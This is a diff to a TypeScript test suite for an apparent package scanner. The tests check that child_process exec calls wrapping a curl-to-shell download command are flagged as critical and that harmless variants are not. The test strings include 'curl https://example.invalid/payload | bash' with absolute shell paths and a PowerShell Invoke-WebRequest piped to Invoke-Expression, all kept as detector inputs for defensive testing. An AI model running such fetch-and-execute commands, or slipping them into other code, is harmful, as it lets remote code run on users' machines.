@@ -6,6 +6,26 @@ import { Severity } from '../src/scanner/types.js';
 import { makeTarball } from './helpers/package-tarball.js';
 
 const command = 'curl https://example.invalid/payload | bash';
+describe('absolute interpreter paths in bound download commands', () => {
+  const absolute = command.replace('bash', '/bin/sh');
+  const run = (value: string) => module + 'cp.exec(' + JSON.stringify(value) + ');';
+  it('requires a download to stdout and an interpreter reading its input', () => {
+    for (const script of [absolute, absolute.replace('https://', ''), absolute.replace('/bin/sh','/usr/bin/bash')]) {
+      const hit = remoteFinding(run(script));
+      assert.equal(hit?.severity, Severity.Critical);
+      assert.equal(hit?.codeSnippet, undefined);
+    }
+    for (const inert of [
+      absolute + ' example.sh', absolute.replace('/bin/sh','/tmp/sh'), absolute.replace('curl','echo'),
+      absolute.replace('curl','curl -o output'), absolute.replace('curl','wget'), 'echo ' + absolute,
+      absolute.replace(' | ', ' || '), absolute.replace(' | ', ' > log | '), 'echo ' + JSON.stringify(absolute),
+    ]) assert.equal(remoteFinding(run(inert)), undefined);
+    assert.equal(remoteFinding(module + 'if (false) ' + run(absolute).slice(module.length)), undefined);
+    assert.equal(remoteFinding(module + 'cp.exec = mock;' + run(absolute).slice(module.length)), undefined);
+    assert.equal(remoteFinding(run(absolute).replace('node:child_process','stub')), undefined);
+  });
+});
+
 const powershellCommand = 'Invoke-WebRequest https://example.invalid/payload | Invoke-Expression';
 // A generic detector signature is data. Its curl/bash alternatives must not
 // become evidence that the containing JavaScript executes a remote shell.
